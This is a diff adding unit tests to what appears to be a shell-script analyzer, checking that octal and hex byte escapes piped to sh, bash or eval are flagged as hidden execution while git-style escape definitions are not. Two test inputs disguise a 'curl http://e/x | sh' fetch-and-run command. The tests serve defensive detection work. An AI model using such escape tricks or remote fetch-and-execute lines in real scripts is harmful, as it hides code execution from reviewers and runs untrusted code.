@@ -213,6 +213,45 @@ TEST_CASE("Obfuscation detectors", "[ast][obf]") {
     CHECK_FALSE(
         analyze_script("base64 -d /usr/share/x.b64 > /usr/share/x.png\n").has(kRuleDecodeExec));
   }
+  SECTION("byte escapes that hide what the text says (1.0.4)") {
+    for (const char* src : {
+             R"sh(eval "$(printf '\164\157\165\143\150 /tmp/x')")sh",
+             R"sh(eval "$(printf '\x74\x6f\x75\x63\x68 /tmp/x')")sh",
+             R"sh(printf '\164\157\165\143\150 /tmp/x' | sh)sh",
+             R"sh(echo -e '\0164\0157\0165\0143\0150 /tmp/x' | bash)sh",
+             R"sh(echo -e '\x74\x6f\x75\x63\x68 /tmp/x' | bash)sh",
+             R"sh(printf '\x%s\x%s\x%s' 69 64 0a | bash)sh",  // the digits come from arguments
+             R"sh(eval "$(printf 'a="\001"\040b="\002"\040c="\033"\040id')")sh",
+         }) {
+      INFO(src);
+      const auto run = analyze_script(std::string(src) + "\n");
+      INFO(run.dump());
+      CHECK(run.severity(kRuleDecodeExec) == Severity::Critical);
+    }
+    // Control characters and bytes beyond ASCII cannot be written as they are:
+    // git 2.47 sets its variables for SOH, STX and ESC in this way.
+    for (const char* src : {
+             R"sh(eval "$(printf '
+	__git_SOH="\001" __git_STX="\002" __git_ESC="\033"
+	__git_LF="\n" __git_CRLF="\r\n"
+')")sh",
+             R"sh(eval "$(printf 'red="\033[31m" green="\x1b[32m" off="\033[0m" ok="\342\234\223"')")sh",
+             R"sh(eval "$(echo -e 'a="\0001"; b="\0002"; c="\0033"')")sh",
+         }) {
+      INFO(src);
+      const auto run = analyze_script(std::string(src) + "\n");
+      INFO(run.dump());
+      CHECK(run.analyzed());
+      CHECK_FALSE(run.has(kRuleDecodeExec));
+      CHECK_FALSE(run.has(kRuleDynamicEval));
+    }
+    // What the text does is analysed all the same.
+    CHECK(analyze_script(R"sh(eval "$(printf 'a="\001" b="\002" c="\033"\012curl http://e/x | sh')")sh"
+                         "\n")
+              .severity(kRuleNetwork) == Severity::Critical);
+    CHECK(analyze_script(R"sh(eval "$(printf 'c\165rl http://e/x | s\150')")sh" "\n")
+              .severity(kRuleNetwork) == Severity::Critical);
+  }
   SECTION("dynamic eval and opaque code") {
     CHECK(analyze_script("x=\"$1\"\neval \"$x\"\n").severity(kRuleDynamicEval) == Severity::High);
     CHECK(analyze_script("source <(cat /tmp/x)\n").has(kRuleDynamicEval));
